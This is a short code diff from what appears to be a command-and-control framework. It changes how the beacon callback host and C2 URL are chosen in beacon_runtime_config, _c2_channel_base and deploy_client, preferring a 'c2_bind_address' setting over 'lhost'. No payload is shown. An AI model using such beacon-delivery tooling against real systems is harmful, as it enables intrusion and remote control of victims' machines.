@@ -292,7 +292,9 @@ def beacon_runtime_config(
     cfg = config or BofDeliveryConfig()
     data = payload if payload is not None else load_payload()
     clean_id = sanitize_client_id(client_id)
-    lhost = str(data.get("lhost", "127.0.0.1"))
+    lhost = str(data.get("c2_bind_address", "") or "").strip()
+    if lhost in ("", "0.0.0.0", "::", "*"):
+        lhost = str(data.get("lhost", "127.0.0.1"))
     c2_port = str(data.get("c2_port", "4444"))
     url = f"https://{lhost}:{c2_port}"
     key_path = Path(cfg.sessions_dir) / "key.aes"
@@ -948,7 +950,9 @@ def _c2_channel_base(cfg: BofDeliveryConfig, payload: dict[str, Any]) -> str:
     Returns:
         A base URL without a trailing slash.
     """
-    host = str(payload.get("lhost", "") or "").strip()
+    host = str(payload.get("c2_bind_address", "") or "").strip()
+    if host in ("", "0.0.0.0", "::", "*"):
+        host = str(payload.get("lhost", "") or "").strip()
     if not host or host in ("0.0.0.0", "::", ""):
         host = cfg.c2_host
     port = str(payload.get("c2_port", "4444"))
@@ -1546,7 +1550,9 @@ def deploy_client(
             "Windows beacon delivery runs through the lazyaddon prompt"
         )
     data = payload if payload is not None else load_payload()
-    payload_lhost = str(data.get("lhost", "127.0.0.1"))
+    payload_lhost = str(data.get("c2_bind_address", "") or "").strip()
+    if payload_lhost in ("", "0.0.0.0", "::", "*"):
+        payload_lhost = str(data.get("lhost", "127.0.0.1"))
     c2_port = str(data.get("c2_port", "4444"))
     hmac_ok = not bool(data.get("c2_require_beacon_hmac", False))
     if not hmac_ok:
